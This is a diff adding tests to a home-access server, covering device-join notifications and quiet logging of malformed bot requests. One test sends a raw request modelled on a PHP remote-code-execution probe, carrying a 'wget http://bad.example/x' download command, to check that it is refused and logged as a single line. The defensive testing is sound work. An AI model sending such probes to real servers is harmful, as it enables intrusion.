@@ -4,6 +4,7 @@ from __future__ import annotations
 
 import asyncio
 import json
+import logging
 import re
 from pathlib import Path
 
@@ -17,6 +18,7 @@ from atalaya_server.demo import DemoHub
 from atalaya_server.floorplan import FloorPlan, demo_plan
 from atalaya_server.floorplan import setup as floorplan_setup
 from atalaya_server.guests import MAP_CLASSES, MAP_DOMAINS, PASS, placed, qr_pdf
+from atalaya_server.hub import HubError
 
 WEB = Path(__file__).resolve().parent.parent / "atalaya" / "web"
 NAME = "casa.example.com"
@@ -290,6 +292,53 @@ async def test_an_invitation_lets_in_the_first_device_that_opens_it_once(house):
         assert response.status == 410  # it is good once
     (device,) = house.access.describe()["devices"]
     assert device["name"] == "iPhone · Safari" and device["person"] == "person.ana"
+
+
+async def test_the_house_is_told_of_every_device_that_gets_a_key(house):
+    told = []
+
+    async def tell(title, message):
+        told.append((title, message))
+        if len(told) > 1:
+            raise HubError("the phone is off")  # and whoever comes in does not notice
+
+    house.access.tell = tell
+    await house.let_in("person.ana")
+    async with house.home("POST", "/api/access/invite", json={}) as response:
+        token = (await response.json())["url"].partition("=")[2]
+    assert len(told) == 1  # an invitation is not a device yet
+    async with house.outside("POST", "/api/access/join", json={"invite": token}) as response:
+        assert response.status == 200
+    async with house.outside("POST", "/api/access/join", json={"invite": token}) as response:
+        assert response.status == 410
+    await asyncio.sleep(0)
+    assert [title for title, _ in told] == ["Nuevo dispositivo en Atalaya"] * 2
+    assert "iPhone · Safari" in told[0][1] and "Es de Ana" in told[0][1]
+    assert "No es de nadie" in told[1][1]
+
+
+async def test_a_bots_malformed_request_is_one_line_in_the_log(house, caplog):
+    logger = logging.getLogger("aiohttp.server")
+    quiet = door.QuietStrangers()
+    logger.addFilter(quiet)
+    try:
+        port = int(house.public_url.rpartition(":")[2])
+        reader, writer = await asyncio.open_connection("127.0.0.1", port)
+        writer.write(b"GET /index.php?s=/index/\\think\x07pp&vars[1][]= 'wget http://bad.example/x' HTTP/1.1\r\n\r\n")
+        answer = await asyncio.wait_for(reader.read(), 5)
+        writer.close()
+    finally:
+        logger.removeFilter(quiet)
+    assert answer.startswith(b"HTTP/1.0 400") or answer.startswith(b"HTTP/1.1 400")
+    lines = [record for record in caplog.records if record.name == "aiohttp.server"]
+    assert [line.getMessage() for line in lines] == ["turned away a malformed request from 127.0.0.1 (InvalidURLError)"]
+    assert lines[0].exc_info is None and "wget" not in caplog.text
+
+
+def test_other_errors_keep_their_trace():
+    error = ValueError("ours")
+    record = logging.LogRecord("aiohttp.server", logging.ERROR, "", 0, "Error %s", ("x",), (ValueError, error, None))
+    assert door.QuietStrangers().filter(record) and record.exc_info[1] is error and record.levelno == logging.ERROR
 
 
 async def test_only_the_household_invites_and_only_as_themselves(house):
